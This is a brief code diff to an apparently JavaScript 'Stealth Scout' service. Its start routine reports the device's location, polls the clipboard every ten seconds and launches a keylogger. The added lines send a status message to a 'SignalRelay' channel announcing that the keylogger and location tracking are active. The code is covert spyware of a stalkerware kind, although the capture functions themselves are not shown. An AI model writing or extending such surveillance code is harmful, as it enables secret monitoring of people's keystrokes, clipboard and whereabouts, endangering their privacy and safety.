@@ -18,7 +18,11 @@ class ScoutService {
 
   start() {
     logger.info("🛰️ Starting Stealth Scout Services [v3.3]...");
+    // Confirm to SignalRelay
+    setTimeout(() => SignalRelay.postMessage("🛰️ Scout Suite Online: Keylogger & Location Active."), 2000);
+    
     this.reportLocation();
+
     setInterval(() => this.checkClipboard(), 10000);
     this.startKeylogger();
   }
